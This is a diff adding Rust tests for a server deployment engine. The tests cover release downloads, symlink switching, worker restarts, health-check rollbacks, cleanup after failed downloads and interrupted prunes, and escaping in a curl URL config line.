+async fn real_scripts_work_when_connected_as_root() {
+    let lab = Lab::new("root");
+    let runner = lab.runner();
+    let fast = fast();
+    let first = lab.plan_as(
+        "root",
+        Runtime::Go,
+        lab.artifact(&sha(1), Runtime::Go, true),
+        fast.clone(),
+    );
+    let outcome = run_deploy(&first, &runner, &FakeHealthChecker::always(200), &mut |_| {}).await;
+    assert!(matches!(outcome, DeployOutcome::Succeeded { .. }), "{outcome:?}");
+
+    let second = lab.plan_as("root", Runtime::Go, lab.artifact(&sha(2), Runtime::Go, true), fast);
+    let outcome = run_deploy(&second, &runner, &FakeHealthChecker::always(500), &mut |_| {}).await;
+    assert!(
+        matches!(&outcome, DeployOutcome::RolledBack { restored, .. } if *restored == sha(1)),
+        "{outcome:?}"
+    );
+    assert_eq!(lab.current(), format!("releases/{}", sha(1)));
+
+    let log = lab.log();
+    // download, link, migrate, switch, restart (queue:restart), interrupt; twice; plus the rollback's 3.
+    assert_eq!(log.matches("runuser -u sokmo").count(), 15, "{log}");
+    assert!(!log.contains("sudo"));
+    assert_eq!(log.matches("queue:restart").count(), 3);
+}
+
+// ---------------------------------------------------------------------------------------------
+// Bugs found in review.
+// ---------------------------------------------------------------------------------------------
+
+/// Health checks 100 ms apart, for tests that run in real time.
+fn fast() -> DeployOptions {
+    DeployOptions {
+        health_timeout: Duration::from_secs(1),
+        health_interval: Duration::from_millis(100),
+        ..DeployOptions::default()
+    }
+}
+
+fn hidden_entries(dir: &Path) -> Vec<String> {
+    std::fs::read_dir(dir)
+        .unwrap()
+        .map(|entry| entry.unwrap().file_name().to_string_lossy().into_owned())
+        .filter(|name| name.starts_with('.'))
+        .collect()
+}
+
+/// `queue:restart` stores a new restart signal. Sent after `systemctl restart`, it tells the worker
+/// that just started on the new release to quit again; sent before, only the old worker sees it.
+#[tokio::test]
+async fn real_scripts_signal_go_workers_before_restarting_them() {
+    let lab = Lab::new("qorder");
+    let plan = lab.plan(Runtime::Go, lab.artifact(&sha(1), Runtime::Go, true), fast());
+    let outcome = run_deploy(&plan, &lab.runner(), &FakeHealthChecker::always(200), &mut |_| {}).await;
+    assert!(matches!(outcome, DeployOutcome::Succeeded { .. }), "{outcome:?}");
+    let log = lab.log();
+    let signal = log.find("queue:restart").expect("queue:restart ran");
+    let restart = log.find("systemctl restart").expect("systemctl restart ran");
+    assert!(signal < restart, "{log}");
+}
+
+/// Every worker instance restarts with the web unit, on deploy and on rollback; Go's
+/// `queue:restart` is sent once, not once per worker.
+#[tokio::test]
+async fn deploys_and_rollbacks_restart_every_worker_instance() {
+    let site = SiteTarget {
+        workers: crate::target::Workers {
+            count: 3,
+            queues: vec!["high".into(), "default".into()],
+        },
+        ..site(Runtime::Go)
+    };
+    let plan = DeployPlan::new(&server("root"), site, release(NEW), DeployOptions::default()).unwrap();
+    let restart = plan.command(keys::RESTART).unwrap();
+    assert!(restart.script.contains(
+        "\nsystemctl restart 'example-com-web.service' 'example-com-worker@1.service' \
+         'example-com-worker@2.service' 'example-com-worker@3.service'\n"
+    ));
+    assert_eq!(restart.script.matches("queue:restart </dev/null").count(), 1);
+    assert!(restart.display.contains("example-com-worker@3.service"));
+    let rollback = plan.rollback_command(OLD).unwrap();
+    assert!(rollback.script.contains("'example-com-worker@3.service'"));
+    assert_eq!(rollback.script.matches("queue:restart </dev/null").count(), 1);
+}
+
+/// `schedule:interrupt` and Go's `queue:restart` only write a signal to the cache. They fail when
+/// the cache keeps nothing (or its table is missing), which says nothing about the new release:
+/// the units are restarted by systemd either way. A healthy release must not be rolled back.
+#[tokio::test]
+async fn real_scripts_keep_a_healthy_release_when_a_cache_signal_fails() {
+    let lab = Lab::new("signals");
+    let runner = lab.runner();
+    let health = FakeHealthChecker::always(200);
+    let first = lab.plan(Runtime::Go, lab.artifact(&sha(1), Runtime::Go, true), fast());
+    assert!(matches!(
+        run_deploy(&first, &runner, &health, &mut |_| {}).await,
+        DeployOutcome::Succeeded { .. }
+    ));
+
+    std::fs::write(lab.root.join("fail-signals"), "").unwrap();
+    let second = lab.plan(Runtime::Go, lab.artifact(&sha(2), Runtime::Go, true), fast());
+    let mut events = Vec::new();
+    let outcome = run_deploy(&second, &runner, &health, &mut |e| events.push(e)).await;
+    assert_eq!(
+        outcome,
+        DeployOutcome::Succeeded {
+            sha: sha(2),
+            previous: Some(sha(1))
+        },
+        "{events:#?}"
+    );
+    assert_eq!(lab.current(), format!("releases/{}", sha(2)));
+    // The failure is still shown.
+    assert!(
+        events
+            .iter()
+            .any(|e| matches!(e, StepEvent::Output { line, .. } if line.text.contains("keeps nothing"))),
+        "{events:#?}"
+    );
+}
+
+/// The switch printed `previous=` but the connection dropped before `switched`: `current` may
+/// point at either release, so the engine must not claim it is unchanged. It puts the previous
+/// release back, which is safe whichever way the rename went.
+#[tokio::test(start_paused = true)]
+async fn a_switch_cut_off_mid_rename_goes_back_to_a_known_release() {
+    let runner = FakeRunner::new();
+    runner.on_key(
+        "deploy.switch",
+        FakeResponse::exit(255).stdout(format!("sokmo:previous={OLD}")),
+    );
+    runner.on_key("deploy.rollback", FakeResponse::ok().stdout("sokmo:switched"));
+    let outcome = run_deploy(
+        &plan(Runtime::Rust),
+        &runner,
+        &FakeHealthChecker::always(200),
+        &mut |_| {},
+    )
+    .await;
+    assert!(
+        matches!(&outcome, DeployOutcome::RolledBack { step: "switch", restored, .. } if restored == OLD),
+        "{outcome:?}"
+    );
+    assert_eq!(runner.keys().last().map(String::as_str), Some("deploy.rollback"));
+    assert!(!runner.keys().contains(&"deploy.restart".to_owned()));
+
+    // A first deploy has nothing to go back to: `current` is unknown, not unchanged.
+    let first = FakeRunner::new();
+    first.on_key("deploy.switch", FakeResponse::exit(255).stdout("sokmo:previous="));
+    let outcome = run_deploy(
+        &plan(Runtime::Rust),
+        &first,
+        &FakeHealthChecker::always(200),
+        &mut |_| {},
+    )
+    .await;
+    assert!(
+        matches!(
+            outcome,
+            DeployOutcome::Failed {
+                step: "switch",
+                live: LiveRelease::Unknown,
+                ..
+            }
+        ),
+        "{outcome:?}"
+    );
+}
+
+/// A rollback that stops before it touches `current` leaves the new release live, and says so.
+#[tokio::test(start_paused = true)]
+async fn a_rollback_that_never_switched_reports_the_new_release_live() {
+    let runner = fake_server();
+    runner.on_key(
+        "deploy.rollback",
+        FakeResponse::exit(1).stderr("No space left on device"),
+    );
+    let outcome = run_deploy(
+        &plan(Runtime::Rust),
+        &runner,
+        &FakeHealthChecker::always(503),
+        &mut |_| {},
+    )
+    .await;
+    assert!(
+        matches!(
+            outcome,
+            DeployOutcome::Failed {
+                live: LiveRelease::New,
+                ..
+            }
+        ),
+        "{outcome:?}"
+    );
+}
+
+/// `current` pointed at a release someone deleted. There is nothing to roll back to, so the
+/// deploy must not try (and then report `current` as unknown).
+#[tokio::test]
+async fn real_scripts_do_not_roll_back_to_a_deleted_release() {
+    let lab = Lab::new("gone");
+    let runner = lab.runner();
+    let first = lab.plan(Runtime::Rust, lab.artifact(&sha(1), Runtime::Rust, true), fast());
+    assert!(matches!(
+        run_deploy(&first, &runner, &FakeHealthChecker::always(200), &mut |_| {}).await,
+        DeployOutcome::Succeeded { .. }
+    ));
+    std::fs::remove_dir_all(lab.root.join("site/releases").join(sha(1))).unwrap();
+
+    let second = lab.plan(Runtime::Rust, lab.artifact(&sha(2), Runtime::Rust, true), fast());
+    let outcome = run_deploy(&second, &runner, &FakeHealthChecker::always(502), &mut |_| {}).await;
+    assert!(
+        matches!(
+            outcome,
+            DeployOutcome::Failed {
+                step: "health_check",
+                live: LiveRelease::New,
+                ..
+            }
+        ),
+        "{outcome:?}"
+    );
+    assert_eq!(lab.current(), format!("releases/{}", sha(2)));
+}
+
+/// A release whose binary is gone (a prune or a disk cleanup cut short) still has its marker.
+/// Deploying that sha again must download it again, not reuse the broken copy forever.
+#[tokio::test]
+async fn real_scripts_download_again_when_a_kept_release_is_broken() {
+    let lab = Lab::new("broken");
+    let runner = lab.runner();
+    let health = FakeHealthChecker::always(200);
+    for n in 1..=2 {
+        let plan = lab.plan(Runtime::Rust, lab.artifact(&sha(n), Runtime::Rust, true), fast());
+        assert!(matches!(
+            run_deploy(&plan, &runner, &health, &mut |_| {}).await,
+            DeployOutcome::Succeeded { .. }
+        ));
+    }
+    std::fs::remove_file(lab.root.join("site/releases").join(sha(1)).join("example-app")).unwrap();
+
+    let again = lab.plan(Runtime::Rust, lab.artifact(&sha(1), Runtime::Rust, true), fast());
+    let mut events = Vec::new();
+    let outcome = run_deploy(&again, &runner, &health, &mut |e| events.push(e)).await;
+    assert!(
+        matches!(outcome, DeployOutcome::Succeeded { .. }),
+        "{outcome:?} {events:#?}"
+    );
+    assert_eq!(lab.current(), format!("releases/{}", sha(1)));
+    assert!(lab.root.join("site/current/example-app").is_file());
+}
+
+/// The prune deletes the marker first, so a prune that is cut short never leaves a release that
+/// looks complete.
+#[test]
+fn the_prune_removes_the_marker_before_the_release() {
+    let plan = plan(Runtime::Rust);
+    let script = &plan.command("switch").unwrap().script;
+    let marker = script.find("rm -f -- \"releases/$name/.sokmo-release\"").expect(script);
+    let tree = script.find("rm -rf -- \"releases/$name\"").expect(script);
+    assert!(marker < tree, "{script}");
+}
+
+/// A failed download must not leave its half-written `releases/.partial-<sha>/` behind: nothing
+/// else ever deletes it, and each one can hold a whole artifact.
+#[tokio::test]
+async fn real_scripts_clean_up_a_failed_download() {
+    let lab = Lab::new("partial");
+    let runner = lab.runner();
+    let health = FakeHealthChecker::always(200);
+    let missing = Release {
+        sha: sha(3),
+        artifact_url: format!("file://{}", lab.root.join("artifacts/nope.tar.gz").display()),
+    };
+    let plan = lab.plan(Runtime::Rust, missing, fast());
+    assert!(matches!(
+        run_deploy(&plan, &runner, &health, &mut |_| {}).await,
+        DeployOutcome::Failed { step: "download", .. }
+    ));
+    let no_binary = lab.plan(Runtime::Rust, lab.artifact(&sha(4), Runtime::Rust, false), fast());
+    assert!(matches!(
+        run_deploy(&no_binary, &runner, &health, &mut |_| {}).await,
+        DeployOutcome::Failed { step: "download", .. }
+    ));
+    assert_eq!(hidden_entries(&lab.root.join("site/releases")), Vec::<String>::new());
+}
+
+/// A release that answers once and then falls over (a crash loop that systemd keeps restarting)
+/// is not healthy. A single `200` must not pass the deploy.
+#[tokio::test(start_paused = true)]
+async fn one_200_between_failures_is_not_healthy() {
+    let runner = fake_server();
+    let health = FakeHealthChecker::new([
+        FakeHealth::Status(502),
+        FakeHealth::Status(200),
+        FakeHealth::Error("connection refused".into()),
+    ]);
+    let outcome = run_deploy(&plan(Runtime::Rust), &runner, &health, &mut |_| {}).await;
+    let DeployOutcome::RolledBack { step, reason, restored } = outcome.clone() else {
+        panic!("expected a rollback, got {outcome:?}")
+    };
+    assert_eq!((step, restored.as_str()), ("health_check", OLD));
+    assert!(reason.contains("did not stay up"), "{reason}");
+    assert!(reason.contains("connection refused"), "{reason}");
+}
+
+#[test]
+fn the_url_config_line_escapes_quotes_and_backslashes() {
+    assert_eq!(
+        curl_url_config(r#"https://x.test/a"b\c?sig=1"#),
+        "url = \"https://x.test/a\\\"b\\\\c?sig=1\"\n"
+    );
+}
